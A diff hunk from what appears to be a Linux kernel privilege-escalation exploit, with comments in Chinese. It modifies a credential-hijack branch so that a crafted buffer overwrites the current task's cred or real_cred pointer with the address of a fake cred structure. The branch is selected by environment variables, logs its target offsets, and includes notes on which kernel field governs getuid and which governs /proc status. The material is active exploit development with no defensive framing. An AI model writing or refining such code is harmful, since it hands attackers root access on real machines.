@@ -2779,10 +2779,14 @@ static void stamp_waiter(void)
             } else if (getenv("G12_CREDHIJACK")) {     /* ★A577: 目标换成 task->cred，写入值换成假 cred 地址 */
                 uint64_t _fake = _bufa + 0xE0UL;
                 *(uint64_t *)(buf + 0x80) = _fake;                 /* 写入值 = 假 cred 地址 */
-                *(uint64_t *)(buf + 0x90) = (uint64_t)g_task + 0x7f8ULL;   /* 目标 = task->cred */
-                { char _cb[128]; snprintf(_cb, sizeof _cb, "credhijack val=%llx tgt=%llx fake=%llx",
-                    (unsigned long long)_fake, (unsigned long long)((uint64_t)g_task + 0x7f8ULL),
-                    (unsigned long long)_fake); mark(_cb); }
+                /* ★A599: /proc/<pid>/status 的 Uid 走 get_task_cred() ⇒ [task,#2032]=real_cred(0x7f0)；
+                 * 进程内 getuid 走 [task,#2040]=cred(0x7f8)。两者不同，必须分开试。 */
+                *(uint64_t *)(buf + 0x90) = (uint64_t)g_task
+                    + (getenv("G12_CRED_REAL") ? 0x7f0ULL : 0x7f8ULL);
+                { char _cb[128]; snprintf(_cb, sizeof _cb, "credhijack val=%llx tgt=%llx fake=%llx slot=%s",
+                    (unsigned long long)_fake, (unsigned long long)((uint64_t)g_task
+                        + (getenv("G12_CRED_REAL") ? 0x7f0ULL : 0x7f8ULL)),
+                    (unsigned long long)_fake, getenv("G12_CRED_REAL") ? "real_cred" : "cred"); mark(_cb); }
             }
             *(uint64_t *)(buf + 0x98) = 0;      /* pi_tree.pc */
             *(uint64_t *)(buf + 0xA0) = 0;
